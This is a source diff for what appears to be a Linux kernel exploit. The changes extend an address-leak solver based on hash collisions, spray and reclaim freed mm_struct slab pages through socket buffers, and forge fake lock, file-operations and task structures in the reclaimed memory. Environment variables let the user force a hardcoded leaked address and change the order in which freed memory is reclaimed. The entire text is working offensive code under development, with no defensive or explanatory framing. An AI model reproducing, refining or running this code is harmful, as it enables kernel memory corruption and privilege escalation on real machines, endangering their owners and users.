@@ -36,10 +36,11 @@
 
 static unsigned g_ks_key_model;
 static uint32_t g_ks_hashsize;
-static gl_word g_fake_lock, g_fake_fops;
+static gl_word g_fake_lock, g_fake_fops, g_fake_task;
 static int (*g_reclaim_svs)[2];
 static uint8_t *g_reclaim_payload;
 static unsigned g_reclaim_made;
+static int g_reclaim_lifo;
 
 struct ks_shared {
     volatile unsigned started, ready;
@@ -194,21 +195,27 @@ static inline uint32_t ks_rol(uint32_t x, unsigned s) {
 #if GL_WORD == 8
 
 static const char *ks_key_model_name(unsigned model) {
-    (void)model;
-    return "4-word key";
+    return model == KS_KEY_16 ? "addr-first 4-word key" : "mm-first 4-word key";
 }
 
 static inline uint32_t ks_hash(uintptr_t addr, gl_word mm, unsigned model, uint32_t hashsize) {
-    (void)model;
     uint64_t page = (uint64_t)addr & ~(uint64_t)(KS_PAGE - 1);
     uint32_t off = (uint32_t)((uint64_t)addr & (KS_PAGE - 1));
     uint32_t a, b, c;
     a = b = c = 0xdeadbeefu + 16u + off;
-    a += (uint32_t)page;
-    b += (uint32_t)(page >> 32);
-    c += (uint32_t)mm;
-    KS_MIX(a, b, c);
-    a += (uint32_t)((uint64_t)mm >> 32);
+    if (model == KS_KEY_16) {
+        a += (uint32_t)page;
+        b += (uint32_t)(page >> 32);
+        c += (uint32_t)mm;
+        KS_MIX(a, b, c);
+        a += (uint32_t)((uint64_t)mm >> 32);
+    } else {
+        a += (uint32_t)mm;
+        b += (uint32_t)((uint64_t)mm >> 32);
+        c += (uint32_t)page;
+        KS_MIX(a, b, c);
+        a += (uint32_t)(page >> 32);
+    }
     KS_FINAL(a, b, c);
     return c & (hashsize - 1);
 }
@@ -479,6 +486,28 @@ static gl_word ks_solve_mm(void) {
             return sample[0];
         }
     }
+#if GL_WORD == 8
+    for (unsigned i = 0; i < sizes && i < KS_WIDE_SIZES; i++) {
+        unsigned need = ks_required_hits(order[i].hashsize);
+        if (need < KS_SOLVE_HITS)
+            need = KS_SOLVE_HITS;
+        for (unsigned tolerate = 0; tolerate <= KS_TOLERATE; tolerate++) {
+            unsigned hits = need + tolerate;
+            if (hits > KS_HITS)
+                break;
+            ks_run_brute_step(0, order[i].hashsize, hits, tolerate, 0, KS_WIDE_STEP, &candidates,
+                              sample, &samples);
+            if (candidates != 1)
+                continue;
+            g_ks_key_model = 0;
+            g_ks_hashsize = order[i].hashsize;
+            info("solved %llx grid free at hashsize %u, %u of %u probes agree", GL_A(sample[0]),
+                 order[i].hashsize, ks_hits_matching(sample[0], 0, order[i].hashsize), KS_HITS);
+            ks_report_candidate(sample[0]);
+            return sample[0];
+        }
+    }
+#endif
     ks_report_probe();
     info("window %llx to %llx", GL_A((gl_word)KS_MM_LOW),
          GL_A((gl_word)(KS_MM_LOW + ks_mm_total_span())));
@@ -530,6 +559,16 @@ static void make_reclaimed_write_payload(gl_word target) {
     slab_u32(payload, RTW_PRIO, 0x7fffffffu);
 }
 
+static void make_reclaimed_leak_payload(gl_word value, gl_word target) {
+    memset(payload, 0, sizeof(payload));
+    slab_word(payload, RTW_PARENT_COLOR, value);
+    slab_word(payload, RTW_RB_RIGHT, 0);
+    slab_word(payload, RTW_RB_LEFT, target);
+    slab_word(payload, RTW_TASK, g_fake_task);
+    slab_word(payload, RTW_LOCK, g_fake_lock);
+    slab_u32(payload, RTW_PRIO, 0x7fffffffu);
+}
+
 static void fill_reclaim_payload(uint8_t *p, gl_word page_base) {
     memset(p, 0, MM_SLAB_SIZE);
     gl_word lock = page_base + RECLAIM_LOCK_OFF;
@@ -549,7 +588,7 @@ static void fill_reclaim_payload(uint8_t *p, gl_word page_base) {
     for (unsigned i = 0; i < TSK_PRIO_SEED_WORDS; i++)
         slab_u32(p, RECLAIM_TASK_OFF + TSK_PRIO_SEED + i * 4u, TSK_PRIO_SEED_VALUE);
     memset(p + RECLAIM_TASK_OFF + TSK_PI_ZERO_LO, 0, TSK_PI_ZERO_HI - TSK_PI_ZERO_LO);
-    if (TSK_PI_ANCHOR)
+    if (TSK_PI_ANCHOR && !g_leak_mode)
         slab_word(p, RECLAIM_TASK_OFF + TSK_PI_ANCHOR, PI_TASK);
 
     slab_word(p, RECLAIM_FOPS_OFF + FOPS_LLSEEK, 0);
@@ -581,17 +620,26 @@ static int setup_socket_reclaim(gl_word page_base) {
         return 0;
     g_fake_lock = page_base + RECLAIM_LOCK_OFF;
     g_fake_fops = page_base + RECLAIM_FOPS_OFF;
+    g_fake_task = page_base + RECLAIM_TASK_OFF;
     return 1;
 }
 
 static int launch_socket_reclaim(void) {
     unsigned sent = 0;
     for (; sent < g_reclaim_made; sent++) {
-        if (send(g_reclaim_svs[sent][0], g_reclaim_payload, RECLAIM_DATA, 0) != RECLAIM_DATA)
+        if (send(g_reclaim_svs[sent][0], g_reclaim_payload, RECLAIM_DATA, 0) !=
+            (ssize_t)RECLAIM_DATA)
             break;
     }
     info("spray holding %u of %u pages", sent, g_reclaim_made);
     return sent != 0;
+}
+
+static gl_word ks_forced_mm(void) {
+    const char *e = getenv("GHOSTLOCK_MM");
+    if (e && *e)
+        return (gl_word)strtoull(e, 0, 0);
+    return (gl_word)MM_HARDCODE;
 }
 
 static int prepare_reclaimed_page(void) {
@@ -599,11 +647,18 @@ static int prepare_reclaimed_page(void) {
     const unsigned spray_n = (1 + MM_PARTIALS) * MM_OBJS;
     int *prep = calloc(prep_n, sizeof(*prep));
     int *spray = calloc(spray_n, sizeof(*spray));
-    int pre[MM_OBJS - 1], post[MM_OBJS];
+    int pre[MM_OBJS_MAX - 1], post[MM_OBJS_MAX];
     if (!prep || !spray)
         return 0;
+    {
+        const char *e = getenv("GHOSTLOCK_RECLAIM_LIFO");
+        g_reclaim_lifo = (e && *e && *e != '0' && MM_SLAB_SIZE <= 0x1000u);
+    }
     pin_core(CONSUMER_CORE);
-    info("shaping the mm_struct cache");
+    if (g_reclaim_lifo)
+        info("shaping the mm_struct cache, single page slab lifo reclaim");
+    else
+        info("shaping the mm_struct cache");
     for (unsigned i = 0; i < prep_n; i++)
         if ((prep[i] = alloc_held_mm()) < 0)
             return 0;
@@ -640,15 +695,20 @@ static int prepare_reclaimed_page(void) {
         if ((post[i] = alloc_held_mm()) < 0)
             return 0;
     waitpid(leak, 0, 0);
-    gl_word leaked_mm = ks_solve_mm();
-    if (!leaked_mm) {
-        bad("leak did not solve, %u waiters piled, %u slow of %u", ks_state->piled,
-            ks_state->slow, KS_TEST_PAGES - 1);
-        return 0;
+    gl_word leaked_mm = ks_forced_mm();
+    if (leaked_mm) {
+        good("child mm 0x%llx hardcoded, leak solve skipped", GL_A(leaked_mm));
+    } else {
+        leaked_mm = ks_solve_mm();
+        if (!leaked_mm) {
+            bad("leak did not solve, %u waiters piled, %u slow of %u", ks_state->piled,
+                ks_state->slow, KS_TEST_PAGES - 1);
+            return 0;
+        }
+        good("child mm 0x%llx, %s, hashsize %u", GL_A(leaked_mm),
+             ks_key_model_name(g_ks_key_model), g_ks_hashsize);
     }
     gl_word page_base = leaked_mm & ~(gl_word)(MM_SLAB_SIZE - 1);
-    good("child mm 0x%llx, %s, hashsize %u", GL_A(leaked_mm),
-         ks_key_model_name(g_ks_key_model), g_ks_hashsize);
     if (!ks_on_mm_grid(leaked_mm)) {
         bad("mm sits %u into its %u byte slab, not a multiple of 0x%x, so the page base is unsafe",
             (uint32_t)(leaked_mm - page_base), MM_SLAB_SIZE, MM_OBJ_SIZE);
@@ -660,17 +720,29 @@ static int prepare_reclaimed_page(void) {
     if (!setup_socket_reclaim(page_base))
         return 0;
 
-    for (unsigned i = 0; i < MM_OBJS - 1; i++)
-        close(pre[i]);
-    close(leak_fd);
-    for (unsigned i = 0; i < MM_OBJS; i++)
-        close(post[i]);
-    for (unsigned i = 0; i < spray_n; i++)
-        close(spray[i]);
-    for (unsigned i = 0; i < prep_n; i++)
-        close(prep[i]);
-    for (unsigned i = 0; i < 16; i++)
-        sched_yield();
+    if (g_reclaim_lifo) {
+        for (unsigned i = 0; i < spray_n; i++)
+            close(spray[i]);
+        for (unsigned i = 0; i < prep_n; i++)
+            close(prep[i]);
+        for (unsigned i = 0; i < MM_OBJS - 1; i++)
+            close(pre[i]);
+        close(leak_fd);
+        for (unsigned i = 0; i < MM_OBJS; i++)
+            close(post[i]);
+    } else {
+        for (unsigned i = 0; i < MM_OBJS - 1; i++)
+            close(pre[i]);
+        close(leak_fd);
+        for (unsigned i = 0; i < MM_OBJS; i++)
+            close(post[i]);
+        for (unsigned i = 0; i < spray_n; i++)
+            close(spray[i]);
+        for (unsigned i = 0; i < prep_n; i++)
+            close(prep[i]);
+        for (unsigned i = 0; i < 16; i++)
+            sched_yield();
+    }
 
     if (!launch_socket_reclaim())
         return 0;
@@ -690,7 +762,7 @@ static int find_reclaim_value(unsigned off, gl_word value) {
     for (unsigned i = 0; i < g_reclaim_made; i++) {
         ssize_t n = recv(g_reclaim_svs[i][1], peek, RECLAIM_DATA, MSG_PEEK | MSG_DONTWAIT);
         gl_word seen = 0;
-        if (n != RECLAIM_DATA)
+        if (n != (ssize_t)RECLAIM_DATA)
             continue;
         memcpy(&seen, peek + off, sizeof(seen));
         if (seen == value) {
@@ -702,7 +774,11 @@ static int find_reclaim_value(unsigned off, gl_word value) {
     return -1;
 }
 
+static int (*g_fops_witness)(unsigned off, gl_word value);
+
 static int find_fake_fops_word(unsigned off, gl_word value) {
+    if (g_fops_witness)
+        return g_fops_witness(off, value);
     return find_reclaim_value(RECLAIM_FOPS_OFF + off, value);
 }
 
